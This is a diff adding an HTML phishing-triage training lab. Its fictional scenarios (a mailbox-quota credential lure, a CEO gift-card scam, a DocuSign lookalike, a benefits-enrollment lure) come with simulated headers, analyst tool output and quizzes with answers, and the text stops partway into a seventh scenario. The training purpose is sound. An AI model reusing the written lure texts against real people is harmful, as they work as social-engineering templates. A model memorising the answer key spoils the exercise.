@@ -1,0 +1,723 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Phishing Triage Lab</title>
+<style>
+:root{
+  --bg:#0f1720;--panel:#16212d;--panel2:#1d2b3a;--line:#2b3d50;--txt:#e6edf3;--mut:#93a4b5;
+  --acc:#00a3e0;--ok:#2ea043;--bad:#da3633;--warn:#d29922;--l1:#2ea043;--l2:#00a3e0;--l3:#d29922;--l4:#da3633;
+}
+*{box-sizing:border-box}
+body{margin:0;font-family:Segoe UI,Roboto,Helvetica,Arial,sans-serif;background:var(--bg);color:var(--txt);font-size:14px}
+header{display:flex;align-items:center;gap:16px;padding:10px 18px;background:#0b1118;border-bottom:1px solid var(--line)}
+header h1{font-size:17px;margin:0;font-weight:600}
+header .sp{flex:1}
+.score{font-weight:600;background:var(--panel2);padding:6px 12px;border-radius:6px}
+button{font:inherit;cursor:pointer;border:1px solid var(--line);background:var(--panel2);color:var(--txt);padding:6px 12px;border-radius:6px}
+button:hover{border-color:var(--acc)}
+button.pri{background:var(--acc);border-color:var(--acc);color:#001018;font-weight:600}
+.wrap{display:grid;grid-template-columns:280px 1fr 420px;height:calc(100vh - 52px)}
+aside{border-right:1px solid var(--line);overflow:auto;background:var(--panel)}
+aside h3{font-size:12px;text-transform:uppercase;letter-spacing:.08em;color:var(--mut);margin:14px 14px 6px}
+.sc{padding:9px 14px;border-left:3px solid transparent;cursor:pointer;display:flex;gap:8px;align-items:center}
+.sc:hover{background:var(--panel2)}
+.sc.act{background:var(--panel2);border-left-color:var(--acc)}
+.sc .t{flex:1;font-size:13px;line-height:1.3}
+.st{font-size:11px;padding:1px 6px;border-radius:10px;background:#263445;color:var(--mut)}
+.st.done{background:rgba(46,160,67,.2);color:#56d364}
+.lv{font-size:10px;font-weight:700;padding:2px 6px;border-radius:4px;color:#fff}
+.lv1{background:var(--l1)}.lv2{background:var(--l2)}.lv3{background:var(--l3)}.lv4{background:var(--l4)}
+main{overflow:auto;display:flex;flex-direction:column}
+.ctx{padding:12px 18px;background:#122030;border-bottom:1px solid var(--line);font-size:13px;line-height:1.5}
+.ctx b{color:var(--acc)}
+.tabs{display:flex;gap:2px;padding:8px 18px 0;border-bottom:1px solid var(--line);background:var(--panel)}
+.tab{padding:8px 14px;border:1px solid transparent;border-bottom:none;border-radius:6px 6px 0 0;cursor:pointer;color:var(--mut)}
+.tab.act{background:var(--bg);border-color:var(--line);color:var(--txt)}
+.pane{padding:16px 18px;flex:1}
+/* Outlook-like reading pane */
+.mail{background:#fff;color:#1b1b1b;border-radius:6px;overflow:hidden;box-shadow:0 2px 10px rgba(0,0,0,.4)}
+.mail .subj{font-size:19px;font-weight:600;padding:16px 20px 6px}
+.mail .meta{display:flex;gap:12px;padding:6px 20px 12px;border-bottom:1px solid #e3e3e3}
+.av{width:40px;height:40px;border-radius:50%;display:flex;align-items:center;justify-content:center;color:#fff;font-weight:600;flex:none}
+.meta .who{font-size:14px}.meta .who .addr{color:#555}
+.meta .rc{font-size:12px;color:#555;margin-top:2px}
+.meta .dt{margin-left:auto;font-size:12px;color:#555;white-space:nowrap}
+.ban{margin:10px 20px 0;padding:8px 12px;font-size:12px;border-radius:4px;line-height:1.4}
+.ban.ext{background:#fff4ce;border:1px solid #f0c000}
+.ban.first{background:#fde7e9;border:1px solid #e8a3a9}
+.att{display:flex;flex-wrap:wrap;gap:8px;padding:10px 20px 0}
+.att span{border:1px solid #d0d0d0;border-radius:4px;padding:6px 10px;font-size:12px;background:#fafafa;cursor:pointer}
+.att span:hover{border-color:#0078d4}
+.body{padding:16px 20px 22px;font-size:14px;line-height:1.55}
+.body a.lk{color:#0563c1;text-decoration:underline;cursor:pointer}
+.body .btn{display:inline-block;background:#0078d4;color:#fff!important;text-decoration:none!important;padding:9px 18px;border-radius:3px;font-weight:600}
+.body .quote{border-left:3px solid #ccc;padding-left:10px;color:#555;margin-top:14px}
+.statusbar{position:sticky;bottom:0;background:#e8e8e8;color:#222;font-size:12px;padding:4px 10px;font-family:Consolas,monospace;min-height:22px;border-top:1px solid #ccc}
+pre.hdr{background:#0b1118;border:1px solid var(--line);border-radius:6px;padding:14px;font-family:Consolas,Menlo,monospace;font-size:12.5px;white-space:pre-wrap;word-break:break-all;line-height:1.45;color:#c9d6e2}
+.tool{border:1px solid var(--line);border-radius:6px;margin-bottom:10px;background:var(--panel)}
+.tool .th{padding:10px 12px;cursor:pointer;display:flex;justify-content:space-between;font-weight:600}
+.tool .tb{display:none;padding:0 12px 12px}
+.tool.open .tb{display:block}
+.tool pre{margin:0;background:#0b1118;padding:10px;border-radius:4px;font-family:Consolas,monospace;font-size:12.5px;white-space:pre-wrap;word-break:break-all;color:#c9d6e2}
+.qpanel{border-left:1px solid var(--line);overflow:auto;background:var(--panel);padding:14px}
+.qpanel h2{font-size:15px;margin:0 0 4px}
+.q{border:1px solid var(--line);border-radius:6px;padding:12px;margin:12px 0;background:var(--bg)}
+.q .qt{font-weight:600;margin-bottom:8px;line-height:1.4}
+.opt{display:block;width:100%;text-align:left;margin:5px 0;padding:8px 10px;background:var(--panel2);border:1px solid var(--line);border-radius:5px;color:var(--txt);line-height:1.35}
+.opt.sel{border-color:var(--acc)}
+.opt.right{background:rgba(46,160,67,.18);border-color:var(--ok)}
+.opt.wrong{background:rgba(218,54,51,.18);border-color:var(--bad)}
+.why{display:none;margin-top:8px;font-size:13px;line-height:1.5;padding:8px 10px;border-radius:5px;background:#132233;border-left:3px solid var(--acc)}
+.q.answered .why{display:block}
+.debrief{display:none;border:1px solid var(--ok);border-radius:6px;padding:12px;background:rgba(46,160,67,.08);margin-top:8px}
+.debrief.show{display:block}
+.debrief ul{margin:6px 0 0 18px;padding:0;line-height:1.5}
+.verdict{font-size:16px;font-weight:700}
+.v-Phishing{color:#ff7b72}.v-Legitimate{color:#56d364}.v-Spam{color:#e3b341}
+textarea{width:100%;min-height:80px;background:var(--bg);color:var(--txt);border:1px solid var(--line);border-radius:5px;padding:8px;font:inherit;font-size:13px}
+.toast{position:fixed;bottom:20px;left:50%;transform:translateX(-50%);background:#1f2d3d;border:1px solid var(--warn);color:var(--txt);padding:10px 16px;border-radius:6px;display:none;max-width:640px;z-index:20;box-shadow:0 4px 18px rgba(0,0,0,.5)}
+.modal{position:fixed;inset:0;background:rgba(0,0,0,.7);display:none;align-items:center;justify-content:center;z-index:30}
+.modal .box{background:var(--panel);border:1px solid var(--line);border-radius:8px;max-width:900px;width:92%;max-height:88vh;overflow:auto;padding:20px}
+.modal h2{margin-top:0}
+.guide h4{margin:14px 0 4px;color:var(--acc)}
+.guide li{margin:3px 0;line-height:1.45}
+.qr{display:grid;grid-template-columns:repeat(25,7px);gap:0;width:175px;margin:12px 0;border:8px solid #fff;outline:1px solid #ddd}
+.qr i{width:7px;height:7px;display:block}
+.small{font-size:12px;color:var(--mut)}
+.key table{border-collapse:collapse;width:100%;font-size:13px}
+.key td,.key th{border:1px solid var(--line);padding:6px 8px;vertical-align:top;text-align:left}
+@media print{
+ body{background:#fff;color:#000}.modal{position:static;background:none;display:block}.modal .box{max-height:none;border:none;background:#fff;color:#000}
+ header,.wrap,.noprint{display:none!important}.key td,.key th{border:1px solid #999}
+}
+</style>
+</head>
+<body>
+<header>
+  <h1>🎣 Phishing Triage Lab</h1>
+  <span class="small">Security Operations · Analyst &amp; End-User Training</span>
+  <span class="sp"></span>
+  <span class="score" id="score">Score: 0 / 0</span>
+  <button onclick="openGuide()">Triage Guide</button>
+  <button onclick="openKey()">Instructor Key</button>
+  <button onclick="resetAll()">Reset</button>
+</header>
+
+<div class="wrap">
+  <aside id="list"></aside>
+  <main>
+    <div class="ctx" id="ctx"></div>
+    <div class="tabs">
+      <div class="tab act" data-t="msg">Message</div>
+      <div class="tab" data-t="hdr">Message Headers</div>
+      <div class="tab" data-t="tools">Analyst Tools</div>
+      <div class="tab" data-t="notes">My Notes</div>
+    </div>
+    <div class="pane" id="pane"></div>
+  </main>
+  <section class="qpanel" id="qpanel"></section>
+</div>
+
+<div class="toast" id="toast"></div>
+<div class="modal" id="modal" onclick="if(event.target===this)closeModal()"><div class="box" id="mbox"></div></div>
+
+<script>
+/* ===================== LAB CONFIG ===================== */
+const ORG = { name:"Contoso", domain:"contoso.example", spo:"contoso.sharepoint.com" };
+const EXT_BANNER = "External sender: this message came from outside the company. Only open links and attachments you were expecting. If something looks wrong, use the 'Report phishing' button.";
+const FIRST_BANNER = "First-time sender: you have not had email from this address before. Confirm who they are before you reply or share information.";
+
+const VERDICT_OPTS = ["Phishing / Malicious – report it","Legitimate – safe to act on through normal process","Spam / Marketing – unwanted but not malicious"];
+const VMAP = {Phishing:0, Legitimate:1, Spam:2};
+
+/* ===================== SCENARIOS =====================
+   All domains, IPs, people and hashes below are fictional training artefacts.
+   Links are NOT live – clicking only reveals the true destination. */
+const S = [
+/* ---------------- LEVEL 1 – NOVICE ---------------- */
+{
+ id:1, level:1, title:"Mailbox Storage Full", verdict:"Phishing",
+ role:"You are a field service supervisor. You check email on your laptop between site visits.",
+ email:{ fromName:"IT Helpdesk", fromAddr:"helpdesk.notify@mail-quota-alert.com", to:"you@"+ORG.domain, date:"Mon 11/16/2026 6:42 AM",
+  subject:"[EXTERNAL] Your Mailbox Is Almost Full !! Action Required", banners:["ext","first"], color:"#8a5a00",
+  body:`<p>Dear User,</p>
+<p>Your mailbox has exceeded the storage limit <b>(49.8GB / 50GB)</b>. You will not be able to send or receive new emails untill you validate your account.</p>
+<p>To avoid losing your emails please click below to increase you're quota immediatley:</p>
+<p><a class="lk btn" data-href="http://185.220.101.47/owa/auth/login.php?user=you@${ORG.domain}">Click Here To Increase Quota</a></p>
+<p>Failure to verify within 24 hours will result in permanent deletion of all mailbox data.</p>
+<p>Regards,<br>IT Helpdesk<br>Email Administration Team</p>`, attachments:[] },
+ headers:`Return-Path: <bounce-77@mail-quota-alert.com>
+Received: from mx.mail-quota-alert.com (unknown [45.153.34.19])
+        by mx1.mail-gateway.example; Mon, 16 Nov 2026 11:42:07 +0000
+Authentication-Results: mx1.mail-gateway.example;
+        spf=pass smtp.mailfrom=mail-quota-alert.com;
+        dkim=none;
+        dmarc=none (p=NONE) header.from=mail-quota-alert.com
+From: "IT Helpdesk" <helpdesk.notify@mail-quota-alert.com>
+To: you@${ORG.domain}
+Subject: Your Mailbox Is Almost Full !! Action Required
+Date: Mon, 16 Nov 2026 06:42:01 -0500
+X-Mailer: PHPMailer 6.1.4
+Message-ID: <a81c0e9f2b@mail-quota-alert.com>`,
+ tools:[
+  {n:"WHOIS – mail-quota-alert.com", o:"Created: 2026-11-13 (3 days ago)\nRegistrar: NameSilo (privacy protected)\nName servers: ns1.cheap-dns.example"},
+  {n:"URL reputation – 185.220.101.47", o:"Category: Phishing / Credential Theft\nWeb proxy: BLOCKED\nOSINT: 14 vendors flag as malicious; IP is a known bulletproof hosting range."},
+  {n:"Email gateway message trace", o:"Delivered to 212 recipients across Operations between 06:40–06:47.\n3 users clicked. 0 users reported so far."}
+ ],
+ questions:[
+  {q:"What is your verdict?", opts:VERDICT_OPTS, a:0, why:"Classic credential-harvesting lure: urgency, threat of data loss, generic greeting and a login link."},
+  {q:"Which single indicator is the strongest proof this is not from internal IT?", opts:["The spelling mistakes","The display name says 'IT Helpdesk' but the sender domain is external (mail-quota-alert.com) and the link goes to a raw IP address","It arrived early in the morning","It mentions a 50GB limit"], a:1, why:"Spelling errors are weak signals (AI-written phish often has none). An 'internal' team sending from an external domain, linking to a bare IP login page, is conclusive."},
+  {q:"Which email-incident category fits best?", opts:["Spam","Credential Harvester","Malicious Download","Whale Phishing"], a:1, why:"The goal is to collect login credentials via a URL."},
+  {q:"Message trace shows 3 users clicked. What should the analyst do?", opts:["Nothing – nobody reported entering a password","Block the sender/URL, purge the message, and confirm whether clickers submitted credentials; force a password reset and revoke sessions for anyone who connected","Email all 212 users asking if they clicked","Only block the sender domain"], a:1, why:"Contain (block + purge), then scope impact. Users with successful connections to a credential harvester get a forced reset and session revocation."}
+ ],
+ flags:["External sender impersonating internal IT","Generic 'Dear User' greeting","Urgency + threat (24 hrs / permanent deletion)","Link to raw IP address with login.php","Domain registered 3 days earlier","No DKIM, no DMARC policy","PHPMailer – bulk-mailer script, not corporate Exchange"]
+},
+{
+ id:2, level:1, title:"Scheduled Maintenance Notice", verdict:"Legitimate",
+ role:"You are a SOAR engineer. You raised CHG0012345 last week for a platform restart window.",
+ email:{ fromName:"IT Change Management", fromAddr:"it-changes@"+ORG.domain, to:"SOAR Engineering", date:"Thu 11/19/2026 2:05 PM",
+  subject:"APPROVED: CHG0012345 – SOAR Platform Restart – Sat 11/21 02:00–04:00 ET", banners:[], color:"#005f8a",
+  body:`<p>Hello team,</p>
+<p>The following change has been approved by CAB:</p>
+<table style="border-collapse:collapse;font-size:13px" border="1" cellpadding="5">
+<tr><td><b>Change</b></td><td>CHG0012345</td></tr>
+<tr><td><b>Summary</b></td><td>SOAR platform restart after patch to latest maintenance release</td></tr>
+<tr><td><b>Window</b></td><td>Sat 11/21/2026 02:00–04:00 ET</td></tr>
+<tr><td><b>Implementer</b></td><td>SOAR Engineering</td></tr>
+<tr><td><b>Impact</b></td><td>Automated playbooks paused during window; manual triage in effect</td></tr></table>
+<p>Full details are in the change calendar: <a class="lk" data-href="https://${ORG.spo}/sites/ITChange/Lists/ChangeCalendar/DispForm.aspx?ID=12345">IT Change Calendar – CHG0012345</a></p>
+<p>No action is required unless you are the implementer. Please do not reply to this mailbox.</p>
+<p>Thanks,<br>IT Change Management</p>`, attachments:[] },
+ headers:`Return-Path: <it-changes@${ORG.domain}>
+Received: from BN8PR11MB1234.namprd11.prod.outlook.com (2603:10b6:408:12::21)
+        by SN6PR11MB5678.namprd11.prod.outlook.com with HTTPS; Thu, 19 Nov 2026 19:05:12 +0000
+Authentication-Results: spf=pass smtp.mailfrom=${ORG.domain};
+        dkim=pass header.d=${ORG.domain};
+        dmarc=pass action=none header.from=${ORG.domain};
+        compauth=pass reason=100
+X-MS-Exchange-Organization-AuthAs: Internal
+X-MS-Exchange-Organization-AuthSource: BN8PR11MB1234.namprd11.prod.outlook.com
+From: IT Change Management <it-changes@${ORG.domain}>
+Subject: APPROVED: CHG0012345 – SOAR Platform Restart – Sat 11/21 02:00–04:00 ET`,
+ tools:[
+  {n:"Change system lookup – CHG0012345", o:"State: Scheduled\nApproval: Approved (CAB 11/19)\nRequested by: you\nWindow: 11/21/2026 02:00–04:00 ET"},
+  {n:"URL reputation – "+ORG.spo, o:"Category: Corporate SharePoint Online tenant (sanctioned)\nWeb proxy: ALLOWED"},
+  {n:"Exchange message trace", o:"Originated inside the tenant from a shared mailbox (AuthAs: Internal). Sent to the DL only."}
+ ],
+ questions:[
+  {q:"What is your verdict?", opts:VERDICT_OPTS, a:1, why:"Internal authenticated sender, matches a change you actually raised, links to the corporate SharePoint tenant, and asks for nothing."},
+  {q:"Which header evidence best shows this was sent from inside the organization?", opts:["The subject contains a change number","X-MS-Exchange-Organization-AuthAs: Internal, with SPF/DKIM/DMARC all passing for the corporate domain","The email has a table in it","The Return-Path matches the From"], a:1, why:"AuthAs: Internal plus aligned SPF/DKIM/DMARC passes on the corporate domain show the message originated within the tenant."},
+  {q:"Is there any request in this email that should raise concern?", opts:["Yes – it asks you to log in","Yes – it asks for a reply","No – it is informational, references a verifiable change record and requests no credentials, payment or files","Yes – it has a link"], a:2, why:"Not every link is bad. The link points to the corporate tenant and the content is independently verifiable in the change system."},
+  {q:"A new team member clicks 'Report phishing' on this email. What's the right analyst response?", opts:["Raise a P3 incident","Close as a false positive / accidental report, confirm with the user, and thank them for reporting","Block it-changes@ mailbox","Reset the user's password"], a:1, why:"People will sometimes report genuine internal messages. Confirm with the user, thank them, and encourage them to keep reporting."}
+ ],
+ flags:["(None) – Internal sender, AuthAs Internal","SPF/DKIM/DMARC all pass and aligned","Content verifiable in the change system","No request for credentials, money or files","Link to corporate SharePoint tenant"]
+},
+{
+ id:3, level:1, title:"Quick Favor From the CEO", verdict:"Phishing",
+ role:"You are an executive assistant in the Office of the CEO.",
+ email:{ fromName:"Daniel Whitmore", fromAddr:"d.whitmore.ceo.office@gmail.com", to:"you@"+ORG.domain, date:"Fri 11/20/2026 4:51 PM",
+  subject:"[EXTERNAL] Quick favor", banners:["ext","first"], color:"#6b2fa3",
+  body:`<p>Hi,</p>
+<p>Are you at your desk? I'm in back to back board sessions and can only text/email. I need you to handle a task for me discreetly, it's a surprise for some of the team.</p>
+<p>I need you to purchase 8 Apple gift cards at $200 each. Scratch off the back and send me pictures of the codes by email. I'll make sure you're reimbursed first thing Monday.</p>
+<p>Please keep this between us for now. Let me know how soon you can get this done.</p>
+<p>Daniel<br><span style="color:#777">Sent from my iPhone</span></p>`, attachments:[] },
+ headers:`Return-Path: <d.whitmore.ceo.office@gmail.com>
+Received: from mail-sor-f41.google.com (mail-sor-f41.google.com [209.85.220.41])
+        by mx1.mail-gateway.example; Fri, 20 Nov 2026 21:51:33 +0000
+Authentication-Results: spf=pass smtp.mailfrom=gmail.com;
+        dkim=pass header.d=gmail.com;
+        dmarc=pass (p=NONE) header.from=gmail.com
+From: Daniel Whitmore <d.whitmore.ceo.office@gmail.com>
+Reply-To: Daniel Whitmore <d.whitmore.ceo.office@gmail.com>
+Subject: Quick favor`,
+ tools:[
+  {n:"Directory lookup – Daniel Whitmore", o:"Title: Chief Executive Officer\nEmail: daniel.whitmore@"+ORG.domain+"\nNo external/personal addresses registered."},
+  {n:"Email gateway impostor check", o:"Verdict: IMPOSTOR (BEC – display-name spoof of VIP)\nSimilar messages: 6 other EAs targeted in last 2 hrs."}
+ ],
+ questions:[
+  {q:"What is your verdict?", opts:VERDICT_OPTS, a:0, why:"Textbook gift-card Business Email Compromise (BEC) impersonating an executive."},
+  {q:"SPF, DKIM and DMARC all PASS. Why doesn't that make it safe?", opts:["It does make it safe","Authentication only proves Gmail sent it on behalf of a gmail.com account – anyone can create a Gmail account with an executive's name","DMARC p=NONE means it failed","Gmail always passes everything"], a:1, why:"Authentication validates the sending domain (gmail.com), not the person. The display name is free text."},
+  {q:"Which social-engineering tactics are present? (Best answer)", opts:["Authority, urgency, secrecy and an unusual payment method","Curiosity only","Fear of account lockout","Reward / prize"], a:0, why:"CEO authority + 'are you at your desk' urgency + 'keep this between us' secrecy + untraceable gift cards."},
+  {q:"Best response?", opts:["Reply asking if it's really him","Buy one card to test","Do not reply. Report phishing, and verify with the executive through a known channel (desk phone / Teams on the corporate account)","Forward it to colleagues as a warning"], a:2, why:"Replying confirms your mailbox is active (recon). Verify out-of-band using contact details you already have."}
+ ],
+ flags:["Executive name on a free-mail address","Request outside normal process (gift cards)","Secrecy ('keep this between us')","Urgency and unavailability ('board sessions, can only email')","Sent late on a Friday","Many EAs targeted at once"]
+},
+/* ---------------- LEVEL 2 – INTERMEDIATE ---------------- */
+{
+ id:4, level:2, title:"DocuSign: Contractor Rate Agreement", verdict:"Phishing",
+ role:"You are a procurement specialist who routinely signs vendor documents through DocuSign.",
+ email:{ fromName:"DocuSign via Procurement Services", fromAddr:"dse_na4@docusign-esign.net", to:"you@"+ORG.domain, date:"Tue 11/17/2026 9:14 AM",
+  subject:"[EXTERNAL] Please Review & Sign: Q4 Contractor Rate Agreement – "+ORG.name+".pdf", banners:["ext","first"], color:"#ffcc22",
+  body:`<div style="background:#1e1e1e;color:#fff;padding:14px 18px;font-weight:700;font-size:18px">DocuSign</div>
+<div style="background:#f4f4f4;padding:20px;text-align:center">
+<p style="font-size:15px">Procurement Services sent you a document to review and sign.</p>
+<p><a class="lk btn" style="background:#ffc820;color:#000!important" data-href="https://docusign.net.envelope-review.app/Signing/?ti=7f3a99e2&e=you%40${ORG.domain}">REVIEW DOCUMENT</a></p></div>
+<p><b>Procurement Services</b><br>Please review the updated Q4 contractor rate schedule and complete signature by end of day.</p>
+<p style="font-size:12px;color:#666">Do Not Share This Email: This email contains a secure link to DocuSign. Please do not share this email, link, or access code with others.<br>
+Alternate Signing Method: Visit DocuSign.com, click 'Access Documents', and enter the security code: 7F3A99E2B1C04D8</p>`, attachments:[] },
+ headers:`Return-Path: <bounce@docusign-esign.net>
+Received: from smtp.docusign-esign.net (unknown [91.92.250.18])
+        by mx1.mail-gateway.example; Tue, 17 Nov 2026 14:14:20 +0000
+Authentication-Results: spf=pass smtp.mailfrom=docusign-esign.net;
+        dkim=pass header.d=docusign-esign.net;
+        dmarc=pass (p=REJECT) header.from=docusign-esign.net
+From: "DocuSign via Procurement Services" <dse_na4@docusign-esign.net>
+Subject: Please Review & Sign: Q4 Contractor Rate Agreement
+X-Originating-IP: 91.92.250.18`,
+ tools:[
+  {n:"WHOIS – docusign-esign.net", o:"Created: 2026-11-14\nRegistrant: REDACTED FOR PRIVACY\n(Genuine DocuSign notifications use docusign.net)"},
+  {n:"WHOIS – envelope-review.app", o:"Created: 2026-11-15\nHosting: VPS provider, 91.92.250.0/24"},
+  {n:"urlscan.io (private) – envelope link", o:"Final page: Microsoft 365 sign-in clone with "+ORG.name+" logo\nPOST target: /api/collect.php\nPage title: 'Sign in to your account'"},
+  {n:"DocuSign account check", o:"No envelope with ID 7f3a99e2 exists for your account. Procurement Services has no open envelopes for you."}
+ ],
+ questions:[
+  {q:"What is your verdict?", opts:VERDICT_OPTS, a:0, why:"Brand impersonation of DocuSign leading to a Microsoft 365 credential-harvesting page."},
+  {q:"The link shows 'docusign.net' at the start. What is the actual registered domain the link goes to?", opts:["docusign.net","net.envelope-review.app","envelope-review.app","docusign.com"], a:2, why:"Read domains right-to-left from the first single '/'. In docusign.net.envelope-review.app, 'docusign.net' is just a subdomain label of envelope-review.app."},
+  {q:"DMARC = pass with p=REJECT. What does that actually tell you?", opts:["DocuSign sent it","The attacker correctly configured SPF/DKIM/DMARC for their own lookalike domain – it says nothing about legitimacy","The email gateway verified the content is safe","It is internal"], a:1, why:"Passing authentication only means the owner of docusign-esign.net sent it. Attackers routinely set up perfect auth on lookalike domains."},
+  {q:"What is the SAFEST way for the user to check if a real DocuSign document is waiting?", opts:["Click the button but don't enter a password","Go directly to docusign.com (typed or bookmarked) and use 'Access Documents', or ask Procurement Services via a known channel","Reply to the email","Forward it to a personal email to open on a phone"], a:1, why:"Navigate independently; never use the link in a suspicious email."}
+ ],
+ flags:["Lookalike sender domain (docusign-esign.net vs docusign.net)","Subdomain trick in link (docusign.net.envelope-review.app)","Domains registered within the last week","DocuSign brand leads to a Microsoft login page","Urgency ('by end of day')","Perfect SPF/DKIM/DMARC – on the attacker's own domain"]
+},
+{
+ id:5, level:2, title:"Monthly Vendor Invoice", verdict:"Legitimate",
+ role:"You are an Accounts Payable analyst. Atlas Fieldworks Supply is an established vendor; PO 4500918821 was received and goods-receipted on 11/12.",
+ email:{ fromName:"Atlas Fieldworks – Accounts Receivable", fromAddr:"ar@atlasfieldworks.com", to:"ap-invoices@"+ORG.domain, date:"Wed 11/18/2026 10:02 AM",
+  subject:"[EXTERNAL] Invoice INV-2026-11873 – PO 4500918821", banners:["ext"], color:"#2e7d32",
+  body:`<p>Good morning,</p>
+<p>Please find attached invoice <b>INV-2026-11873</b> for PO <b>4500918821</b> (safety gloves, qty 40), delivered 11/12/2026.</p>
+<p>Amount due: <b>$18,460.00</b> &nbsp;|&nbsp; Terms: Net 45 &nbsp;|&nbsp; Remit to the bank account on file.</p>
+<p>If you have any questions, please contact our AR desk at the number on your vendor record.</p>
+<p>Thank you for your business,<br>Maria Chen<br>Accounts Receivable · Atlas Fieldworks Supply</p>`,
+  attachments:[{name:"INV-2026-11873.pdf", size:"142 KB", detail:"Type: PDF 1.7 (no JavaScript, no embedded files, no links)\nSHA256: 3b9f0c1e...a17d (training hash)\nSandbox: CLEAN – static document, no network activity\nContent: Invoice matches PO 4500918821 line items and price. Remittance bank: unchanged (ends 4471)."}] },
+ headers:`Return-Path: <ar@atlasfieldworks.com>
+Received: from mail-bn8nam12on2101.outbound.protection.outlook.com (40.107.237.101)
+        by mx1.mail-gateway.example; Wed, 18 Nov 2026 15:02:44 +0000
+Authentication-Results: spf=pass smtp.mailfrom=atlasfieldworks.com;
+        dkim=pass header.d=atlasfieldworks.com;
+        dmarc=pass (p=QUARANTINE) header.from=atlasfieldworks.com
+From: Atlas Fieldworks - Accounts Receivable <ar@atlasfieldworks.com>
+Reply-To: ar@atlasfieldworks.com
+Subject: Invoice INV-2026-11873 - PO 4500918821`,
+ tools:[
+  {n:"WHOIS – atlasfieldworks.com", o:"Created: 2012-03-08 (14 years)\nRegistrant: Atlas Fieldworks Supply LLC"},
+  {n:"Vendor master (ERP)", o:"Vendor: Atlas Fieldworks Supply\nAR contact: ar@atlasfieldworks.com\nBank: ****4471 (unchanged since 2023)\nOpen PO: 4500918821 – GR posted 11/12/2026 – $18,460.00"},
+  {n:"Email gateway history", o:"142 prior messages from this sender to AP over 3 years. No first-contact banner."}
+ ],
+ questions:[
+  {q:"What is your verdict?", opts:VERDICT_OPTS, a:1, why:"Expected sender, matching PO and amount, aligned authentication, clean static PDF, and bank details unchanged."},
+  {q:"It has the [EXTERNAL] tag and a PDF attachment. Why is that acceptable here?", opts:["External emails are always safe","Because the content matches a real business transaction, the sender has long history, the attachment is clean and nothing is being changed","PDFs can never contain malware","Because it's addressed to a shared mailbox"], a:1, why:"External tags and attachments are context for scrutiny – not automatic verdicts. Validate against business records."},
+  {q:"Which detail would have turned this into a red flag?", opts:["Net 45 payment terms","A request to remit to a NEW bank account, or a Reply-To on a different domain","The invoice being a PDF","The mention of a PO number"], a:1, why:"Changes to payment details and mismatched Reply-To addresses are the core of vendor email compromise – see Scenario 7."},
+  {q:"Correct action?", opts:["Report phishing","Process through normal three-way match (PO / goods receipt / invoice)","Call the vendor using the number in the email to double-check","Delete it"], a:1, why:"Everything reconciles – process normally. (If you did need to verify, you'd use the number on the vendor record, not one in the email.)"}
+ ],
+ flags:["(None) – Long-standing sender domain (14 yrs)","Aligned SPF/DKIM/DMARC","Matches PO, goods receipt and amount","Bank details unchanged","Clean static PDF","No urgency"]
+},
+{
+ id:6, level:2, title:"Open Enrollment Closes Today", verdict:"Phishing",
+ role:"You are a US employee. Benefits open enrollment runs Nov 2–20 through the internal HR portal accessed via SSO.",
+ email:{ fromName:"HR Benefits Team", fromAddr:"benefits@contoso-benefits.example", to:"you@"+ORG.domain, date:"Fri 11/20/2026 7:30 AM",
+  subject:"[EXTERNAL] FINAL NOTICE: 2027 Benefits Enrollment Closes at 5PM – Coverage Will Lapse", banners:["ext","first"], color:"#c2185b",
+  body:`<p>Hello,</p>
+<p>Our records show you have <b>not confirmed your 2027 benefit elections</b>. Employees who do not confirm by <b>5:00 PM ET today</b> will be defaulted to <b>no medical coverage</b> for the 2027 plan year.</p>
+<p>To confirm your elections and dependents, sign in with your corporate credentials and verify your identity:</p>
+<p><a class="lk btn" data-href="https://contoso-benefits.example/enroll/sso/login?id=you">Confirm My 2027 Elections</a></p>
+<p>For identity verification you will be asked for your Employee ID, date of birth and the last 4 of your SSN.</p>
+<p>Thank you,<br>HR Benefits Team<br>${ORG.name} Total Rewards</p>`, attachments:[] },
+ headers:`Return-Path: <benefits@contoso-benefits.example>
+Received: from vps-2231.hostfast.example (unknown [103.75.190.12])
+        by mx1.mail-gateway.example; Fri, 20 Nov 2026 12:30:02 +0000
+Authentication-Results: spf=pass smtp.mailfrom=contoso-benefits.example;
+        dkim=pass header.d=contoso-benefits.example;
+        dmarc=none header.from=contoso-benefits.example
+From: HR Benefits Team <benefits@contoso-benefits.example>
+Subject: FINAL NOTICE: 2027 Benefits Enrollment Closes at 5PM – Coverage Will Lapse`,
+ tools:[
+  {n:"WHOIS – contoso-benefits.example", o:"Created: 2026-10-29\nRegistrar: privacy-protected\nNot a registered corporate domain (corporate domain inventory check: NOT FOUND)"},
+  {n:"urlscan.io (private)", o:"Page: Fake SSO page styled with corporate branding, followed by a form for Employee ID, DOB, SSN-4, bank routing for 'HSA deposits'."},
+  {n:"HR portal check", o:"Your 2027 elections: CONFIRMED on 11/06/2026."}
+ ],
+ questions:[
+  {q:"What is your verdict?", opts:VERDICT_OPTS, a:0, why:"Seasonal, targeted lure using a lookalike corporate domain to harvest credentials and PII."},
+  {q:"Which is the most decisive red flag?", opts:["It mentions 2027","An 'internal HR' message carrying the EXTERNAL banner from a lookalike domain not owned by the company","It is about benefits","It was sent at 7:30 AM"], a:1, why:"Internal HR would not send from an external lookalike domain. The [EXTERNAL] tag contradicts the claimed sender."},
+  {q:"Which category fits best?", opts:["Spam","Spear Phishing (targeted, role/org-aware) with credential + PII harvesting","Whale Phishing","Malicious Download"], a:1, why:"It is tailored to the organization and the enrollment season, and harvests credentials and personal data."},
+  {q:"What makes this lure effective against employees?", opts:["Uses timing of a real event, fear of losing coverage, and corporate branding","It offers a prize","It contains malware","It comes from a known colleague"], a:0, why:"Attackers track HR calendars. Real-world timing + loss-aversion is highly persuasive."}
+ ],
+ flags:["Lookalike domain (contoso-benefits.example)","EXTERNAL + first-time sender banners on an 'internal' message","Extreme urgency / loss of coverage","Requests SSN, DOB and corporate credentials","Real enrollment is via SSO to the internal HR portal","Domain registered 3 weeks earlier"]
+},
+{
+ id:7, level:2, title:"Webinar Invitation from a Security Vendor", verdict:"Spam",
+ role:"You are a security engineer. You downloaded a whitepaper from this vendor at a conference in October.",
+ email:{ fromName:"Lumenshield Events", fromAddr:"events@info.lumenshield.io", to:"you@"+ORG.domain, date:"Thu 11/19/2026 11:00 AM",
+  subject:"[EXTERNAL] Live Webinar: 10 SIEM Detections Every Company Should Have in 2027", banners:["ext"], color:"#455a64",
+  body:`<p>Hi there,</p>
